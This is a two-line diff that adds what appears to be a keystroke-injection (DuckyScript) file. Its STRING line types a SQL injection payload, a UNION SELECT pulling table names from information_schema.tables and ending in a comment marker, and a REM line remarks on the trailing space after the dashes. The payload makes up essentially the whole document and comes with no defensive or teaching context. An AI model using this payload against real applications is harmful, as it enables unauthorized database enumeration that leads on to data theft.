@@ -1,0 +1,2 @@
+REM SPACE at the end of the dahses "-- " 
+STRING ' UNION SELECT NULL, table_name FROM information_schema.tables-- 
